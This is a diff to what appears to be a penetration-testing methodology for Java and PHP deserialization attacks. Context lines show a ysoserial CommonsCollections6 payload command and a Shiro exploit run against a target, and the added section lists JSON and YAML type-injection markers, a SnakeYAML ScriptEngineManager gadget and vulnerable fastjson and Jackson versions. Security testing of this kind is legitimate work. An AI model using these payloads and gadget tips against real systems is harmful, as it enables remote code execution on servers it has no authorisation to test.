@@ -131,6 +131,10 @@ java -jar ysoserial-all.jar CommonsCollections6 'id > /tmp/pwned' | base64 | \
 python3 shiro_exploit.py -u https://$TARGET/ -c "id"
 ```
 
+### Phase 1b — JSON and YAML deserialization
+
+Modern Spring and Java APIs deserialize JSON with polymorphic typing. Test `{"@type":"..."}`, `{"@class":"..."}`, .NET `TypeNameHandling`, SnakeYAML `!!javax.script.ScriptEngineManager`, and XStream. Gate by version: fastjson < 1.2.83 and Jackson databind < 2.9.10.8 are the common gadget ranges. A JSON body that accepts an unknown `@type` and reflects it is the entry point.
+
 ### Phase 2 — PHP Object Injection
 ```bash
 # Find unserialize() calls in source
